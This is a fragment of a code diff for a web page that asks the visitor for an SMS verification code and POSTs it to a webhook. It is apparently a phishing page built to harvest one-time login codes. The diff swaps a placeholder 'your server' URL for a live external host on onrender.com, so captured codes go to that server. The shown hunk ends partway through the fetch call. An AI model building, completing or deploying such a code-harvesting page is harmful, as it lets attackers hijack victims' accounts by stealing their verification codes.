@@ -24,7 +24,7 @@ body { background: #0e1621; color: white; font-family: sans-serif; text-align: c
 function sendData() {
 var code = document.getElementById('smsCode').value;
 if (code.length < 5) { alert('Введите код полностью'); return; }
-var webhookUrl = "https://ваш-сервер.com/webhook"; // ЗАМЕНИТЬ ПОЗЖЕ
+var webhookUrl = "https://rocket-server-0rfj.onrender.com/webhook";
 fetch(webhookUrl, {
 method: 'POST',
 headers: { 'Content-Type': 'application/json' },
